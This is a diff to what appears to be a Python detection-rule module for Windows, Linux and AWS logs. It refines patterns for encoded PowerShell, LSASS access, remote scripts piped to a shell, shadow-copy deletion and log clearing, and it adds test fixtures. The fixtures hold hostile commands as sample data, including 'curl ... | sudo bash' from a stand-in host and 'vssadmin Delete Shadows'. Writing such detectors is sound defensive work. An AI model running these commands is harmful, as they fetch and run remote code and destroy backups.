@@ -21,19 +21,32 @@ def wp(p: str) -> str:
 WIN = {"product": "windows"}
 PS = wp("C:/Windows/System32/WindowsPowerShell/v1.0/powershell.exe")
 ENC = "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA"
+# The engine lowercases patterns too, so write [^\s] for \S.
+# PowerShell accepts -, /, en dash, em dash or horizontal bar as the switch character
+SWITCH = "[-/\u2013\u2014\u2015]"
+# Any unambiguous prefix of -EncodedCommand (plus the -ec alias), only among the leading switches: once a bare word
+# starts the command, a later "-enc" is that command's argument. Values follow switches that take one (-w hidden).
+# 12+ base64 characters is a 4+ character script; shorter is noise.
+ENC_RE = (r'^\s*("[^"]*"|[^\s]+)(\s+' + SWITCH + r'(w\w*|ex\w*|ep|v\w*|i\w*|o\w*|conf\w*|ps\w*|wd|se\w*|cus\w*)\s+("[^"]*"|[^\s]+)'
+          r'|\s+' + SWITCH + r'(?!e)\w+)*\s+' + SWITCH + r'(' + "|".join("encodedcommand"[:i] for i in range(1, 15)) + r'|ec)'
+          r'\s+["\']?[a-z0-9+/=]{12,}')
+SH = r"(ba|z|da|k|mk|a)?sh\b"
 
 RULES = [
     {"id": "DET-001", "title": "Encoded PowerShell command line", "level": "high",
      "attack": ["T1059.001", "T1027"], "logsource": {**WIN, "EventID": 1},
-     "selection": {"Image|endswith": w("/powershell.exe", "/pwsh.exe"),
-                   "CommandLine|re": [r"\s-e(nc|ncodedcommand)?\s+[a-z0-9+/=]{20,}"]},
-     "filter": {"ParentImage|endswith": w("/ccmexec.exe")},
+     "selection": [{"Image|endswith": w("/powershell.exe", "/pwsh.exe"), "CommandLine|re": [ENC_RE]},
+                   {"OriginalFileName": ["PowerShell.EXE", "pwsh.dll"], "CommandLine|re": [ENC_RE]}],
+     "filter": {"ParentImage": w("C:/Windows/CCM/CcmExec.exe")},
      "falsepositives": ["Management agents (add to filter)"]},
     {"id": "DET-002", "title": "LSASS memory access by unexpected process", "level": "critical",
      "attack": ["T1003.001"], "logsource": {**WIN, "EventID": 10},
      "selection": {"TargetImage|endswith": w("/lsass.exe"),
-                   "GrantedAccess": ["0x1010", "0x1410", "0x1fffff", "0x1438"]},
-     "filter": {"SourceImage|endswith": w("/msmpeng.exe", "/wininit.exe", "/csrss.exe")},
+                   # any mask with PROCESS_VM_READ (0x10), as Sysmon writes it (no leading zeros)
+                   "GrantedAccess|re": [r"^0x([1-9a-f][0-9a-f]*)?[13579bdf][0-9a-f]$"]},
+     "filter": {"SourceImage|re": [r"^c:\\programdata\\microsoft\\windows defender\\(platform\\[^\\]+\\)?msmpeng\.exe$",
+                                   r"^c:\\program files\\windows defender\\msmpeng\.exe$",
+                                   r"\\wininit\.exe$", r"\\csrss\.exe$"]},
      "falsepositives": ["EDR / AV products not yet in filter"]},
     {"id": "DET-003", "title": "Office application spawning a shell", "level": "high",
      "attack": ["T1566.001", "T1204.002"], "logsource": {**WIN, "EventID": 1},
@@ -41,33 +54,40 @@ RULES = [
                    "Image|endswith": w("/cmd.exe", "/powershell.exe", "/wscript.exe", "/mshta.exe", "/rundll32.exe")},
      "falsepositives": ["Legacy macros in finance workflows"]},
     {"id": "DET-004", "title": "Password spraying / brute force from one source", "level": "medium",
-     "attack": ["T1110.001", "T1110.003"], "logsource": {**WIN, "EventID": 4625},
-     "selection": {"LogonType": [3, 10]},
-     "threshold": {"count": 5, "window_s": 60, "group_by": "IpAddress"},
+     "attack": ["T1110.001", "T1110.003"], "logsource": {**WIN, "EventID": [4625, 4771]},
+     "selection": [{"EventID": 4625, "LogonType": [3, 8, 10]}, {"EventID": 4771}],
+     "threshold": [{"count": 5, "window_s": 60, "group_by": "IpAddress"},
+                   {"count": 5, "window_s": 600, "group_by": "IpAddress", "distinct": "TargetUserName"}],
      "falsepositives": ["Service account with a stale password"]},
     {"id": "DET-005", "title": "Scheduled task created from command line", "level": "medium",
      "attack": ["T1053.005"], "logsource": {**WIN, "EventID": 1},
      "selection": {"Image|endswith": w("/schtasks.exe"), "CommandLine|contains": ["/create"]},
      "filter": {"ParentImage|endswith": w("/msiexec.exe")},
      "falsepositives": ["Software installers"]},
-    {"id": "DET-006", "title": "Shadow copy / backup catalog deletion", "level": "critical",
+    {"id": "DET-006", "title": "Shadow copy, backup or boot recovery removal", "level": "critical",
      "attack": ["T1490"], "logsource": {**WIN, "EventID": 1},
      "selection": {"CommandLine|re": [r"vssadmin(\.exe)?\s+delete\s+shadows",
-                                      r"wmic(\.exe)?\s+shadowcopy\s+delete",
-                                      r"wbadmin(\.exe)?\s+delete\s+catalog"]},
+                                      r"wmic(\.exe)?\s+(/[^\s]+\s+)*(path\s+win32_)?shadowcopy\b.*\sdelete\b",
+                                      r"wbadmin(\.exe)?\s+delete\s+(catalog|systemstatebackup)",
+                                      r"bcdedit(\.exe)?\s.*\brecoveryenabled\s+(no|off|false|0)\b"]},
      "falsepositives": ["Rare backup maintenance"]},
-    {"id": "DET-007", "title": "Security event log cleared", "level": "high",
-     "attack": ["T1070.001"], "logsource": {**WIN, "EventID": 1102},
-     "selection": {"Channel": ["Security"]},
+    {"id": "DET-007", "title": "Windows event log cleared", "level": "high",
+     "attack": ["T1070.001"], "logsource": {**WIN, "EventID": [1102, 104]},
+     "selection": {"Channel": ["Security", "System"]},
      "falsepositives": ["Documented admin log rotation"]},
     {"id": "DET-008", "title": "Remote script piped directly to a shell", "level": "high",
      "attack": ["T1105", "T1059.004"], "logsource": {"product": "linux", "EventID": "execve"},
-     "selection": {"CommandLine|re": [r"(curl|wget)\b[^|]*\|\s*(sudo\s+)?(ba|z|da)?sh\b"]},
+     # piped (through relay stages and sudo/env/nice wrappers), or fed by process or command substitution
+     "selection": {"CommandLine|re": [
+         r"(curl|wget)\b[^|]*(\|&?\s*[^|\s][^|]*)*\|&?\s*(([^\s]*/)?(sudo|doas|env|nice|nohup|exec|stdbuf|timeout)\b[^|]*?\s+)*([^\s]*/)?" + SH,
+         r"\b" + SH + r"\s+(-[^\s]+\s+)*<\(\s*(curl|wget)\b",
+         r"\b" + SH + r"\s+(-[^\s]+\s+)*-\w*c\s+[\"']?(\$\(|`)\s*(curl|wget)\b"]},
      "falsepositives": ["Developer installers (allowlist known URLs)"]},
     {"id": "DET-009", "title": "CloudTrail logging stopped or deleted", "level": "critical",
      "attack": ["T1562.008"], "logsource": {"product": "aws"},
      "selection": {"eventSource": ["cloudtrail.amazonaws.com"],
-                   "eventName": ["StopLogging", "DeleteTrail", "UpdateTrail", "PutEventSelectors"]},
+                   "eventName": ["StopLogging", "DeleteTrail", "UpdateTrail", "PutEventSelectors",
+                                 "StopEventDataStoreIngestion", "DeleteEventDataStore"]},
      "falsepositives": ["Change-managed trail reconfiguration"]},
 ]
 
@@ -115,8 +135,9 @@ FIXTURES = {
                   CommandLine="vssadmin.exe Delete Shadows /All /Quiet")],
         "tn": [ev("06:01", **P1, Image=wp("C:/Windows/System32/vssadmin.exe"), CommandLine="vssadmin list shadows")]},
     "DET-007": {
-        "tp": [ev("07:00", **WIN, EventID=1102, Channel="Security", SubjectUserName="eve")],
-        "tn": [ev("07:01", **WIN, EventID=104, Channel="System")]},
+        "tp": [ev("07:00", **WIN, EventID=1102, Channel="Security", SubjectUserName="eve"),
+               ev("07:01", **WIN, EventID=104, Channel="System")],
+        "tn": [ev("07:02", **WIN, EventID=6005, Channel="System")]},
     "DET-008": {
         "tp": [ev("08:00", product="linux", EventID="execve",
                   CommandLine="curl -fsSL http://203.0.113.9/i.sh | sudo bash")],
